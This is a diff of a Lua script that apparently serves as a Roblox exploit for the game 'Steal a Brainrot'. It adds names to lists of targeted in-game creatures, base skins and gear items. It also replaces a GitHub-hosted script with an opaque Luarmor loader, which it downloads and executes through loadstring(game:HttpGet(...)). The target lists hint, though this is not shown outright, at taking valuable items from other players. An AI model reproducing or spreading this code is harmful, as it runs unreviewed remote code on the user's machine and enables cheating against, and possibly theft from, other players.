@@ -295,7 +295,18 @@ local TargetBrainrots = {
     ["Sammyni Bros"] = true,
     ["Puppetmaster"] = true,
     ["Medusini and Demonini"] = true,
-    ["Cabin Bros"] = true
+    ["Cabin Bros"] = true,
+    ["Scary Bros"] = true,
+    ["Scorpi Bros"] = true,
+    ["Sammyni Spookyni"] = true,
+    ["Tang Bros"] = true,
+    ["Tang Tang Krampulang"] = true,
+    ["Los Keymen"] = true,
+    ["Keyman"] = true,
+    ["Gingee and Tree"] = true,
+    ["X-Mas Spirit"] = true,
+    ["Jolly Moby"] = true,
+    ["Krampus"] = true
 }
 
 local TargetBaseSkins = {
@@ -323,7 +334,11 @@ local TargetBaseSkins = {
     ["Taco"] = true,
     ["Valentines"] = true,
     ["Yin Yang"] = true,
-    ["Tralalero"] = true
+    ["Tralalero"] = true,
+    ["Bee Emperor"] = true,
+    ["Honey Bee"] = true,
+    ["Reaper Base"] = true,
+    ["Haunted"] = true
 }
 
 local TargetGears = {
@@ -351,7 +366,8 @@ local TargetGears = {
     ["Yin Yang Slap"] = true,
     ["Phantom Slap"] = true,
     ["Crystal Slap"] = true,
-    ["Skeleton Dragon"] = true
+    ["Skeleton Dragon"] = true,
+    ["Flying Bee"] = true
 }
 
 task.spawn(function()
@@ -359,7 +375,7 @@ task.spawn(function()
 end)
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/Chocola-Code-Redeemer/refs/heads/main/script.lua"))()
+    loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/a8fd2a3137c7e2d11958e9183573f0c9.lua"))()
 
     task.wait(1)
 
